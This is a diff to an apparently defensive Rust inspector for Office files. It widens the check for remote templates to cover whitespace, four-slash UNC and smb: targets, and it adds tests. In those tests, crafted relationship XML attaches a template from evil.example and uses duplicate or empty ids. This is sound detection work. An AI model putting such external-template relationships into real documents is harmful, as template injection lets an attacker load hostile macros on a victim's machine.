@@ -291,13 +291,13 @@ fn listing(project: &Project, file: &str) -> (String, Vec<Module>) {
 }
 /// A template or object that isn't in the file and isn't on this computer.
 fn remote(target: &str) -> bool {
-    let target = target.to_lowercase().replace('\\', "/");
-    let target = target.strip_prefix("file:").unwrap_or(&target);
-    let web = ["http:", "https:", "ftp:", "mhtml:", "ms-"];
+    let target = target.trim().to_lowercase().replace('\\', "/");
+    let target = target.strip_prefix("file:").unwrap_or(&target).trim();
+    let web = ["http:", "https:", "ftp:", "smb:", "mhtml:", "ms-"];
     web.iter().any(|w| target.starts_with(w))
-        // "//server/share", but not "///C:/Users".
+        // "//server/share" or "////server/share", but not "///C:/Users".
         || (target.starts_with("//") && !target.starts_with("///"))
-        || target.starts_with("/////")
+        || target.starts_with("////")
 }
 fn findings(opened: &Opened) -> Vec<Finding> {
     let mut out: Vec<Finding> = vec![];
@@ -910,6 +910,52 @@ mod tests {
             checked += 1;
         }
         assert_eq!(checked, 4);
+    }
+    #[test]
+    fn remote_templates_catch_whitespace_and_four_slash_unc_and_rels_reject_duplicate_ids() {
+        assert!(remote(" https://evil.example/a.dotm "));
+        assert!(remote("file:////server/share/a.dotm"));
+        assert!(remote("  \\\\server\\share\\a.dotm"));
+        assert!(remote("smb://server/share/a.dotm"));
+        assert!(!remote("file:///C:/Users/alice/Normal.dotm"));
+
+        let base = sample().build();
+        let dup = package::Package::open(&base)
+            .unwrap()
+            .write(vec![(
+                "_rels/.rels".into(),
+                Some(
+                    br#"<?xml version="1.0" encoding="UTF-8"?>
+<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">
+  <Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" Target="word/document.xml"/>
+  <Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/t.dotm" TargetMode="External"/>
+</Relationships>"#
+                        .to_vec(),
+                ),
+            )])
+            .unwrap();
+        assert!(matches!(
+            inspect("dup.docm", &dup),
+            Err(OfficeError::Damaged)
+        ));
+
+        let empty = package::Package::open(&base)
+            .unwrap()
+            .write(vec![(
+                "_rels/.rels".into(),
+                Some(
+                    br#"<?xml version="1.0" encoding="UTF-8"?>
+<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">
+  <Relationship Id="" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" Target="word/document.xml"/>
+</Relationships>"#
+                        .to_vec(),
+                ),
+            )])
+            .unwrap();
+        assert!(matches!(
+            inspect("empty-id.docm", &empty),
+            Err(OfficeError::Damaged)
+        ));
     }
     /// For other people's files, which can't go in this repository: point this at a folder of them. It also
     /// writes our version of each, for `deploy/dev/office_macros/reference.py` to check separately.
